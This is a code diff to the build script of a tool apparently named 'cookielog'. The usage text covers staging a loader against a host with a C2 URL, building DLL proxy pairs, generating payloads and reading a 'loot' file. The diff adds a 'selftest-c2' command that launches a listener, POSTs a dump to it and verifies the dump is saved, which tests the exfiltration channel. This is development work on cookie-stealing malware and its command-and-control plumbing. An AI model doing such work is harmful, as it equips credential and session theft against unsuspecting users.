@@ -9,6 +9,7 @@
     python build.py stage HOST --c2 URL    # patch loader, append host
     python build.py proxy DLL --c2 URL     # stage a native x64 DLL proxy pair
     python build.py test                   # unit tests (stdlib unittest)
+    python build.py selftest-c2            # end-to-end listener POST proof
     python build.py hash                   # sha256 of bin/
 
 The old .bat files stay callable; they are the toolchain layer. This script is
@@ -300,6 +301,15 @@ def cmd_coverage(args):
     return 0
 
 
+def cmd_selftest_c2(args):
+    """End-to-end C2 proof: spawn listen.py, POST a synthetic dump, verify disk."""
+    from cklog import auto_network as N
+
+    ok, detail = N.selftest_c2()
+    print(("[+] selftest-c2 PASS: %s" if ok else "[-] selftest-c2 FAIL: %s") % detail)
+    return 0 if ok else 1
+
+
 def main(argv=None):
     ap = argparse.ArgumentParser(description="cookielog build and staging")
     sub = ap.add_subparsers(dest="cmd", required=True)
@@ -312,6 +322,7 @@ def main(argv=None):
     sub.add_parser("hash", help="sha256 of bin/")
     sub.add_parser("test", help="unit tests")
     sub.add_parser("coverage", help="read loot/coverage.jsonl")
+    sub.add_parser("selftest-c2", help="end-to-end listener POST and ingest proof")
 
     st = sub.add_parser("stage", help="patch loader and append host")
     st.add_argument("host")
@@ -329,7 +340,7 @@ def main(argv=None):
     fn = {"check": cmd_check, "verify": cmd_verify, "all": cmd_all,
           "payload": cmd_payload, "keytool": cmd_keytool, "hash": cmd_hash,
           "test": cmd_test, "stage": cmd_stage, "proxy": cmd_proxy,
-          "coverage": cmd_coverage}[args.cmd]
+          "coverage": cmd_coverage, "selftest-c2": cmd_selftest_c2}[args.cmd]
     return fn(args)
 
 
